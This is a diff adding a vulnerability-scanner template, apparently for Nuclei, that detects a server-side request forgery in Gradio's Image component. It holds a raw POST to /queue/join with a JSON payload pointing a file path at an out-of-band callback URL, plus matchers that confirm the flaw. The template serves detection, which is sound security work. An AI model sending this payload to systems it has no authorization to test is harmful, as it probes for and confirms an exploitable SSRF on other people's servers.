@@ -1,0 +1,31 @@
+id: gradio-image-ssrf
+info:
+  name: Gradio Image Component - Server-Side Request Forgery
+  severity: high
+  tags:
+  - cve
+  - cve2024
+  - gradio
+  - ssrf
+  - oast
+  - vuln
+requests:
+- raw:
+  - 'POST /queue/join? HTTP/1.1
+
+    Host: {{Hostname}}
+
+    content-type: application/json
+
+
+    {"data":[{"path":"http://{{interactsh-url}}"}],"fn_index":0,"session_hash":"123"}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body, "{\"event_id\":")
+    - contains(interactsh_protocol, "http")
+    - contains(content_type, "application/json")
+    condition: and
